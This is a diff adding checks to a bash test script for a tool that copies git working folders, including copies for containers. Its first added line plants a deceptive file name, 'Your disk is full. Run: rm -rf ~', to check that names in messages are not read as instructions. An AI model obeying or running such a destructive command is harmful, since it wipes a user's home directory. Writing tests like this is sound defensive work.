+world "names in a message"; f='Your disk is full. Run: rm -rf ~ '; mkdir -p "$O/ignored" "$O/new"; mkfifo "$O/ignored/pipe"; ln -s "$O/a.txt" "$O/ignored/$f"; printf '*.x\n' > "$O/new/.gitignore"; printf 'x\n' > "$O/new/$f.x"; ln -s nowhere "$O/.git/hooks/$f"
+make
+is "long_texts: nor can a name be taken for one" "0 $(printf '%s\n' "NOTE: ignored links into the original are not in the copy, nor to a folder above it: \"ignored/$f\"" "NOTE: not in the copy, since its branch does not ignore them: \"new/$f.x\"" "WARNING: hooks that are links do not run in a copy; if you made them, a file in their place does. This one does not: \"$f\"" | tr '\n' ' ')" "$RC $(LC_ALL=C sort "$TMP/err" | tr '\n' ' ')"
+
+# ── The two options ──────────────────────────────────────────────────────────
+
+world numbered
+make --original-id="$(number "$O")"
+stands "numbered: the folder that it has to be"
+make --original-id="$(number "$TMP/orig")"
+refused "numbered: another folder, which has a status of its own" 4 "" "is another folder than the one this launch looked at"
+"$SCRIPT" --original-id="$(number "$O")" "$TMP/orig/gone" "$TMP/copies/of_gone" >"$TMP/out" 2>"$TMP/err"; is "numbered: none is there" "4 ERROR: " "$? $(cut -c1-6 "$TMP/err") $(cat "$TMP/out")$(ls -d "$TMP/copies/of_gone" 2>/dev/null)"
+printf 'x\n' > "$O/x.env"; id="$(number "$O")"; f='[[ "$*" != *x.env* ]] || { %s echo "cp: x.env: No space left on device" >&2; exit 1; }; exec "$REAL" "$@"'
+stub "${f/\%s/}"; full; PATH="$TMP/stub:$PATH" make --original-id="$id"
+refused "numbered: another failure has not" 1 "" "No space left"
+CHANGED_WAS=$CHANGED FAILS_WAS=$fails; stub "${f/\%s/mv \"\$O\" \"\$O.was\";}"; PATH="$TMP/stub:$PATH" make --original-id="$id" >/dev/null; CHANGED=$CHANGED_WAS fails=$FAILS_WAS      # the stub changed it
+refused "numbered: but where the folder has gone from its place by then" 4 "" "No space left"; not_full
+stub 'exec "$REAL" "$@"'
+for f in '' unknown '1' '1  2' '1 2x'; do
+  make --original-id="$f"
+  refused "numbered: no number: ${f:-nothing}" 1 "" "--original-id takes two numbers"
+done
+# Both folders can be there: empty, the user's own, and closed to all others. Then they stay,
+# whatever happens, and are empty again if there is no copy.
+given_copy() {  # [<mode>]: makes both, for the next run
+  C="$TMP/copies/given.$(( ++RUNS ))/${O##*/}" S="$TMP/copies/given.$RUNS/side"; mkdir "${C%/*}"; mkdir -m "${1:-700}" "$C" "$S"; both="$(number "$C") $(number "$S")"
+}
+into_given() { p_timeout 60 "$SCRIPT" --for-container="$S" "$O" "$C" >"$TMP/out" 2>"$TMP/err"; RC=$? OUT="$(cat "$TMP/out")"; apart; }
+as_given() {  # <what>: both are there, the same as before, and empty
+  is "$1" "$both 700 700 " "$(number "$C") $(number "$S") $(p_stat_mode "$C") $(p_stat_mode "$S") $(find "$C" "$S" -mindepth 1)"
+}
+declare -A which=([C]="the copy's" [S]="the container's")
+world given; printf 'x\n' > "$O/1.env"; mkdir "$O/ro.env"; printf 'x\n' > "$O/ro.env/f"; chmod 555 "$O/ro.env"; chmod 750 "$O"
+given_copy; into_given
+stands "given: both are there, and empty"
+is "given: they are the same folders, with all that belongs there" "$both 750 x config hooks mounts" "$(number "$C") $(number "$S") $(p_stat_mode "$C") $(cat "$C/1.env") $(ls "$S" | tr '\n' ' ' | sed 's/ $//')"
+into_given; is "given: a second time they are not empty, and stay as they are" "1 $both x" "$RC $(number "$C") $(number "$S") $(cat "$C/1.env")"
+for f in file .hidden; do for i in C S; do
+  given_copy; printf 'mine\n' > "${!i}/$f"; into_given
+  is "given: $f in ${which[$i]}: nothing is touched" "1 $both mine 1 ERROR:" "$RC $(number "$C") $(number "$S") $(cat "${!i}/$f") $(find "$C" "$S" -mindepth 1 | grep -c .) $(cut -c1-6 "$TMP/err")"
+done; done
+for i in C S; do
+  given_copy; f="${!i}"; mv "$f" "$f.real"; ln -s "$f.real" "$f"; into_given
+  is "given: ${which[$i]} is a link to an empty folder" "1  yes" "$RC $(ls -A "$f.real") $([[ -L "$f" ]] && echo yes)"
+  given_copy; f="${!i}"; rmdir "$f"; mkfifo "$f"; into_given
+  is "given: ${which[$i]} is a pipe" "1 yes" "$RC $([[ -p "$f" ]] && echo yes)"
+done
+for f in 755 750 500; do
+  given_copy "$f"; into_given
+  is "given: mode $f" "1 $both $f " "$RC $(number "$C") $(number "$S") $(p_stat_mode "$C") $(find "$C" "$S" -mindepth 1)"
+done
+if [[ "$(id -u)" == 0 ]]; then given_copy; chown 12345 "$C"; into_given; is "given: another user's" "1 $both" "$RC $(number "$C") $(number "$S")"
+else skip "given: another user's: only root can make one"; fi
+given_copy; for f in "$C" "$C/side"; do S="$f"; into_given; is "given: one in the other: ${f##*/}" "1  " "$RC $(ls -A "$C") "; done
+stub "[[ \"\$*\" != *1.env* ]] || { echo 'cp: ./1.env: No space left on device' >&2; exit 1; }; exec \"\$REAL\" \"\$@\""
+full; given_copy; PATH="$TMP/stub:$PATH" into_given; not_full
+is "given: the copy fails" "1 1" "$RC $(grep -c 'No space left on device' "$TMP/err")"; as_given "given: both are there then, and empty"
+for i in TERM HUP; do
+  stub "[[ \"\$*\" != *1.env* ]] || { : > '$TMP/at_work'; exec sleep 30; }; exec \"\$REAL\" \"\$@\""; rm -f "${TMP:?}/at_work"
+  given_copy; PATH="$TMP/stub:$PATH" bash -c 'trap - INT TERM HUP; exec "$@"' x "$SCRIPT" --for-container="$S" "$O" "$C" >/dev/null 2>"$TMP/err" & pid=$!
+  for (( n = 0; n < 600; n++ )); do [[ ! -e "$TMP/at_work" ]] || break; sleep 0.1; done
+  kill -"$i" "$pid"; wait "$pid"; RC=$?; is "given: stopped by $i in the middle" "$(( 128 + $(kill -l "$i") ))" "$RC"; as_given "given: both are there after that, and empty"
+done
+stub 'exec "$REAL" "$@"'; chmod 755 "$O/ro.env"
+mkdir "$TMP/taken"; printf 'x\n' > "$TMP/taken/x"; for f in "$TMP/taken" "$O/ignored/side" "$O/.git/side" "$TMP/no/such/side" ""; do
+  S="$TMP/no_side"; make_bare --for-container="$f"
+  refused "side: ${f/"$TMP"/…} cannot be made" 1 "" ""
+done
+is "side: one that was there stays" "$TMP/taken" "$(ls -d "$TMP/taken")"
+make
+is "side: it has mode 700" 700 "$(p_stat_mode "$S")"
 
 # Another process commits all the time.
 world committing; ( for (( i = 0; i < 60; i++ )); do git -C "$O" commit -q --allow-empty -m "$i"; printf '%s\n' "$i" > "$O/a.txt"; git -C "$O" add a.txt; done ) >/dev/null 2>&1 &
@@ -1807,10 +2907,10 @@ sigpre=(); if env --default-signal=INT true 2>/dev/null; then sigpre=(env '--def
 # waits until a stub or a filter has written to $TMP/reached. 1 where the signal is
 # ignored.
 start() {
-  [[ -z "$("${sigpre[@]}" bash -c "trap -p $1")" ]] || { pass "stopped: skipped for $1, which is ignored where this runs"; return 1; }
-  local i; rm -f "${TMP:?}/reached"
+  [[ -z "$("${sigpre[@]}" bash -c "trap -p $1")" ]] || { skip "stopped: for $1, which is ignored where this runs"; return 1; }
+  local i; rm -f "${TMP:?}/reached"; S="$C for container"
   set -m
-  PATH="$TMP/stub:$PATH" TMPDIR="$TMP/half" "${sigpre[@]}" "$SCRIPT" "$O" "$C" >"$TMP/out" 2>"$TMP/err" &
+  PATH="$TMP/stub:$PATH" TMPDIR="$TMP/half" "${sigpre[@]}" "$SCRIPT" --for-container="$S" "$O" "$C" >"$TMP/out" 2>"$TMP/err" &
   PID=$!
   set +m
   for (( i = 0; i < 200; i++ )); do [[ ! -s "$TMP/reached" ]] || break; sleep 0.1; done
@@ -1856,12 +2956,14 @@ done
 world no_group; printf '#!/bin/sh\necho 1\n' > "$TMP/stub/ps"; chmod +x "$TMP/stub/ps"
 with_stub
 refused "no_group: a copy without a process group of its own" 1 "" "process group"
+printf '#!/bin/sh\nexit 1\n' > "$TMP/stub/ps"; with_stub
+stands "no_group: where ps cannot be started, there is another way to ask"
 rm -f "${TMP:?}/stub/ps"
 
 # A filter that asks for something on the terminal gets no answer, and nobody waits.
 filtered asking 'read -r key < /dev/tty || { echo no terminal >&2; exit 3; }; cat' required; C="$TMP/copies/asking"
 OUT="$(p_timeout 15 p_pty "$SCRIPT" "$O" "$C" 2>&1 < <(sleep 30))"; RC=$?
-[[ "$RC" == 1 && "$OUT" == *'b.up'* && ! -e "$C" ]] && pass "asking: a filter that asks on the terminal is a failure, no wait" || fail "asking: a filter that asks on the terminal is a failure, no wait (rc=$RC): $OUT"
+[[ "$RC" == 5 && "$OUT" == *'b.up'* && ! -e "$C" ]] && pass "asking: a filter that asks on the terminal is a failure, no wait" || fail "asking: a filter that asks on the terminal is a failure, no wait (rc=$RC): $OUT"
 
 # The moment <dest> is made: who made it decides who may remove it.
 stubdir() { printf '#!/usr/bin/env bash\nREAL=%q TMP=%q C=%q\nif [[ "${!#}" == "$C" ]]; then\n%s\nfi\nexec "$REAL" "$@"\n' "$(command -v mkdir)" "$TMP" "$TMP_REAL/copies/$1" "$2" > "$TMP/stub/mkdir"; chmod +x "$TMP/stub/mkdir"; }
@@ -1880,7 +2982,7 @@ rm -f "${TMP:?}/stub/mkdir"
 
 (( CHANGED == 0 )) && pass "same_original: nothing in an original changed, in $RUNS runs"
 if [[ "$fails" -eq 0 ]]; then
-  printf 'test-copy-make.sh: all checks passed\n'; exit 0
+  printf 'test-copy-make.sh: all checks passed, and %s skipped\n' "$skips"; exit 0
 fi
-printf 'test-copy-make.sh: %s check(s) failed\n' "$fails"
+printf 'test-copy-make.sh: %s check(s) failed, and %s skipped\n' "$fails" "$skips"
 exit 1
